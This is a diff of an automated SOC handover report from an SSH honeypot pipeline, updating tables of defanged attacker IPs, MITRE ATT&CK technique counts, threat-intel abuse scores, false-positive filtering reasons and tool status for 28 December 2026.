+| `71.6.232[.]27` | 1 | 2026-12-28 08:46 | 2026-12-28 08:46 | 8s | 0 | `T1592` | 🟢 LOW |
+| `74.235.141[.]66` | 1 | 2026-12-28 17:46 | 2026-12-28 17:47 | 10s | 0 | `T1592` | 🟢 LOW |
+| `77.226.241[.]53` | 1 | 2026-12-28 03:40 | 2026-12-28 03:42 | 120s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]168` | 1 | 2026-12-28 09:30 | 2026-12-28 09:30 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]168` | 1 | 2026-12-28 12:02 | 2026-12-28 12:02 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]168` | 1 | 2026-12-28 14:31 | 2026-12-28 14:31 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]168` | 1 | 2026-12-28 17:06 | 2026-12-28 17:06 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]168` | 1 | 2026-12-28 19:45 | 2026-12-28 19:45 | 0s | 0 | `T1592` | 🟢 LOW |
+| `78.154.184[.]168` | 1 | 2026-12-28 07:24 | 2026-12-28 07:24 | 0s | 0 | `T1592` | 🟢 LOW |
+| `80.66.83[.]43` | 1 | 2026-12-28 08:47 | 2026-12-28 08:47 | 0s | 0 | `T1592` | 🟢 LOW |
+| `80.82.77[.]139` | 1 | 2026-12-28 04:51 | 2026-12-28 04:51 | 0s | 0 | `T1592` | 🟢 LOW |
+| `80.94.92[.]179` | 1 | 2026-12-28 15:11 | 2026-12-28 15:11 | 0s | 0 | `T1592` | 🟢 LOW |
+| `80.94.92[.]179` | 1 | 2026-12-28 17:27 | 2026-12-28 17:27 | 0s | 0 | `T1592` | 🟢 LOW |
+| `83.171.89[.]209` | 1 | 2026-12-28 02:58 | 2026-12-28 03:00 | 120s | 0 | `T1592` | 🟢 LOW |
+| `85.155.15[.]188` | 1 | 2026-12-28 04:07 | 2026-12-28 04:07 | 10s | 0 | `T1592` | 🟢 LOW |
+| `85.155.15[.]188` | 1 | 2026-12-28 07:49 | 2026-12-28 07:49 | 10s | 0 | `T1592` | 🟢 LOW |
+| `87.251.64[.]141` | 1 | 2026-12-28 11:11 | 2026-12-28 11:11 | 0s | 0 | `T1592` | 🟢 LOW |
+| `89.248.172[.]12` | 1 | 2026-12-28 08:43 | 2026-12-28 08:43 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]10` | 1 | 2026-12-28 04:00 | 2026-12-28 04:00 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]10` | 1 | 2026-12-28 08:39 | 2026-12-28 08:39 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]10` | 1 | 2026-12-28 12:01 | 2026-12-28 12:01 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]14` | 1 | 2026-12-28 09:29 | 2026-12-28 09:29 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]14` | 1 | 2026-12-28 17:03 | 2026-12-28 17:03 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]50` | 1 | 2026-12-28 08:54 | 2026-12-28 08:54 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]56` | 1 | 2026-12-28 10:57 | 2026-12-28 10:57 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]63` | 1 | 2026-12-28 06:18 | 2026-12-28 06:19 | 10s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]71` | 1 | 2026-12-28 03:17 | 2026-12-28 03:17 | 5s | 1 | `T1110.001 · T1592` | 🟢 LOW |
+| `93.174.93[.]12` | 1 | 2026-12-28 08:43 | 2026-12-28 08:43 | 0s | 0 | `T1592` | 🟢 LOW |
+| `93.176.34[.]126` | 1 | 2026-12-28 16:26 | 2026-12-28 16:26 | 0s | 0 | `T1592` | 🟢 LOW |
 
 ---
 
@@ -1131,16 +1524,16 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | IP | Country | ISP | Abuse Score | OTX Pulses |
 |---|---|---|---|---|
-| `92.118.39[.]14` | RO | DMZHOST | **100** ⚠️ | 50 |
-| `47.237.23[.]192` | SG | Alibaba Cloud LLC | **100** ⚠️ | 7 |
-| `77.239.124[.]168` | NL | ROCKET & MARINICA LTD | **100** ⚠️ | 50 |
-| `47.84.25[.]197` | SG | Alibaba Cloud LLC | **100** ⚠️ | 7 |
-| `205.237.152[.]164` | US | KanOkla Communications, LLC | **100** ⚠️ | 6 |
-| `85.198.98[.]125` | RU | Beget LLC | **100** ⚠️ | 3 |
-| `193.47.62[.]147` | NL | BESTDC LIMITED | **100** ⚠️ | 50 |
-| `64.226.95[.]163` | DE | DigitalOcean, LLC | **100** ⚠️ | 2 |
-| `78.128.114[.]118` | BG | Tamatiya EOOD | **100** ⚠️ | 50 |
-| `8.222.160[.]238` | SG | Alibaba Cloud (Singapore) Private Limited | **100** ⚠️ | 7 |
+| `47.250.38[.]28` | MY | Alibaba Cloud - MY | **100** ⚠️ | 3 |
+| `46.98.61[.]87` | UA | FREGAT | **100** ⚠️ | 4 |
+| `188.253.125[.]104` | SG | Akari Networks (Singapore) | **100** ⚠️ | 9 |
+| `47.238.192[.]129` | HK | ALIBABA CLOUD - HK | **100** ⚠️ | 4 |
+| `8.219.150[.]56` | SG | Alibaba Cloud (Singapore) Private Limited | **100** ⚠️ | 7 |
+| `103.118.50[.]227` | IN | Indian Institute of Technology Ropar | **100** ⚠️ | 21 |
+| `190.6.16[.]35` | VE | Net Uno, C.A. | **100** ⚠️ | 0 |
+| `45.168.47[.]120` | BR | TURBONET CAXIAS | **100** ⚠️ | 2 |
+| `61.142.44[.]132` | CN | CHINANET Guangdong province network | **100** ⚠️ | 13 |
+| `66.132.224[.]226` | US | Censys, Inc. | **100** ⚠️ | 50 |
 
 ---
 
@@ -1148,27 +1541,28 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | TTP ID | Count |
 |---|---|
-| [T1592](https://attack.mitre.org/techniques/T1592) | 72 |
-| [T1078](https://attack.mitre.org/techniques/T1078) | 70 |
-| [T1083](https://attack.mitre.org/techniques/T1083) | 3 |
-| [T1110.001](https://attack.mitre.org/techniques/T1110/001) | 3 |
-| [T1105](https://attack.mitre.org/techniques/T1105) | 1 |
+| [T1592](https://attack.mitre.org/techniques/T1592) | 368 |
+| [T1078](https://attack.mitre.org/techniques/T1078) | 351 |
+| [T1059.004](https://attack.mitre.org/techniques/T1059/004) | 69 |
+| [T1083](https://attack.mitre.org/techniques/T1083) | 12 |
+| [T1057](https://attack.mitre.org/techniques/T1057) | 8 |
 
 ---
 
-## 🔕 False Positive Summary (26 filtered)
+## 🔕 False Positive Summary (50 filtered)
 
 | Reason | Count |
 |---|---|
-| AbuseIPDB score 0 below threshold 25 | 11 |
+| AbuseIPDB score 0 below threshold 25 | 19 |
+| AbuseIPDB score 12 below threshold 25 | 1 |
 | AbuseIPDB score 13 below threshold 25 | 1 |
+| AbuseIPDB score 14 below threshold 25 | 1 |
 | AbuseIPDB score 15 below threshold 25 | 1 |
 | AbuseIPDB score 17 below threshold 25 | 1 |
-| AbuseIPDB score 2 below threshold 25 | 4 |
-| AbuseIPDB score 21 below threshold 25 | 1 |
-| AbuseIPDB score 23 below threshold 25 | 2 |
-| AbuseIPDB score 5 below threshold 25 | 1 |
-| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 4 |
+| AbuseIPDB score 19 below threshold 25 | 3 |
+| AbuseIPDB score 2 below threshold 25 | 2 |
+| AbuseIPDB score 24 below threshold 25 | 1 |
+| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 20 |
 
 > FP threshold: AbuseIPDB score < 25. Known scanner ISPs auto-filtered.
 
@@ -1179,19 +1573,19 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 | Tool | Role | Status |
 |---|---|---|
 | Tool 05  | Network Monitor (port 2222) | ✅ HEALTHY |
-| Tool 26  | Incident Timeline Generator | ✅ 112 cases |
-| Tool 34  | Credential Extractor        | ✅ 1528 attempts |
-| Tool 35  | SSH Fingerprint Aggregator  | ✅ 11 fingerprints |
-| Tool 36  | Command Clustering          | ✅ 9 clusters |
-| Tool 27  | Threat Intel Feeder         | ✅ 95 IPs enriched |
-| Tool 29  | False Positive Tracker      | ✅ 26 filtered (23.2%) |
+| Tool 26  | Incident Timeline Generator | ✅ 527 cases |
+| Tool 34  | Credential Extractor        | ✅ 1077 attempts |
+| Tool 35  | SSH Fingerprint Aggregator  | ✅ 31 fingerprints |
+| Tool 36  | Command Clustering          | ✅ 92 clusters |
+| Tool 27  | Threat Intel Feeder         | ✅ 367 IPs enriched |
+| Tool 29  | False Positive Tracker      | ✅ 50 filtered (9.5%) |
 | Tool 30  | Metric Exporter             | ✅ stats.json written |
-| Tool 30b | ASN Clustering              | ✅ 53 ASNs |
+| Tool 30b | ASN Clustering              | ✅ 117 ASNs |
 | Tool 31  | Malware Analyzer            | ✅ 49 files |
 | Tool 33  | YARA Classifier             | ✅ 39 classified |
 | Tool 28  | SOC Handover Report         | ✅ This report (v2.2) |
 
-> **Report grouping:** 56 priority case(s) shown individually · 28 recon entry/entries in table (2 group(s) consolidating 4 session(s)).
+> **Report grouping:** 342 priority case(s) shown individually · 131 recon entry/entries in table (4 group(s) consolidating 8 session(s)).
 
 ---
 
@@ -1226,4 +1620,4 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 _Generated by THIR · Tool 28 v2.3 · SOC Handover Report Generator_  
 _Pipeline: `Aegispub/thir-ha · Oracle Cloud HA_  
-_Report time: 2026-12-28T03:47:39Z_
+_Report time: 2026-12-28T21:49:35Z_
